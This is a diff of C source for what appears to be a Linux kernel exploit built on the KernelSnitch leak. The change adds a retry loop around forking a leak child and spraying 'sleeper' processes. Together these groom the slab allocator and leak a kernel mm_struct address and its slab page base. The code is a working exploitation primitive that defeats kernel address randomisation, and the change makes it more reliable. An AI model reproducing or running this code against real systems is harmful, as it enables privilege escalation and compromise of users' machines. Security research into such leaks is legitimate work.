@@ -452,35 +452,40 @@ int main(int argc, char **argv) {
     printf("[rc] pre sleepers=%d t=%llums\n", npids, (unsigned long long)(now_ms() - t0));
     fflush(stdout);
 
-    /* ---- 2. leak child: its own mm is what KernelSnitch leaks --------- */
-    pid_t leak = fork();
-    if (leak == 0) {
-        ks_worker(o);
-        /* Free the mm on the parent's CPU so its slab freezes onto the same
-           per-CPU cpu_partial list as all sleeper frees. */
-        pin_cpu(g_parent_cpu);
-        _exit(0);
-    }
-    if (leak <= 0) { printf("[rc] fork leak failed\n"); kill_reap_all(pids, npids); return 1; }
-
-    /* ---- 3. post sleepers: fill the leak child's slab ----------------- */
+    /* ---- 2+3+4. leak child + post sleepers, retry on rejection ------- */
     int post_start = npids;
-    for (int i = 0; i < post_n && npids < RC_MAX_PIDS; i++) {
-        pid_t p = fork_sleeper();
-        if (p <= 0) { printf("[rc] fork post failed at %d errno=%d\n", i, errno); break; }
-        pids[npids++] = p;
+    uint64_t mm = 0;
+    for (int attempt = 0; attempt < 3; attempt++) {
+        memset(o, 0, 4096);
+        pid_t leak = fork();
+        if (leak == 0) {
+            ks_worker(o);
+            /* Free the mm on the parent's CPU so its slab freezes onto the
+               same per-CPU cpu_partial list as all sleeper frees. */
+            pin_cpu(g_parent_cpu);
+            _exit(0);
+        }
+        if (leak <= 0) { printf("[rc] fork leak failed errno=%d\n", errno); break; }
+        /* post sleepers: fill the leak child's slab */
+        int before = npids;
+        for (int i = 0; i < post_n && npids < RC_MAX_PIDS; i++) {
+            pid_t p = fork_sleeper();
+            if (p <= 0) { printf("[rc] fork post failed at %d errno=%d\n", i, errno); break; }
+            pids[npids++] = p;
+        }
+        printf("[rc] attempt=%d post sleepers=%d total=%d t=%llums\n", attempt,
+               npids - before, npids, (unsigned long long)(now_ms() - t0));
+        fflush(stdout);
+        int lw = 0;
+        while (!o->done && lw++ < 180000) usleep(1000);
+        waitpid(leak, NULL, 0);
+        if (o->done && o->mm && o->model_ok == 1) { mm = o->mm; break; }
+        printf("[rc] leak attempt %d rejected (done=%d model_ok=%d ncons=%d) -> retry\n",
+               attempt, o->done, o->model_ok, o->ncons);
+        fflush(stdout);
     }
-    printf("[rc] post sleepers=%d total=%d t=%llums\n", npids - post_start, npids,
-           (unsigned long long)(now_ms() - t0));
-    fflush(stdout);
-
-    /* ---- 4. wait leak result ------------------------------------------ */
-    int lw = 0;
-    while (!o->done && lw++ < 180000) usleep(1000);
-    waitpid(leak, NULL, 0);
-    uint64_t mm = o->mm;
-    printf("[rc] leak done=%d mm=%#llx page_base=%#llx ncons=%d model_ok=%d t=%llums\n",
-           o->done, (unsigned long long)mm,
+    printf("[rc] leak done mm=%#llx page_base=%#llx ncons=%d model_ok=%d t=%llums\n",
+           (unsigned long long)mm,
            (unsigned long long)(mm & ~(SLAB_BYTES - 1)), o->ncons, o->model_ok,
            (unsigned long long)(now_ms() - t0));
     if (!mm || o->model_ok != 1) {
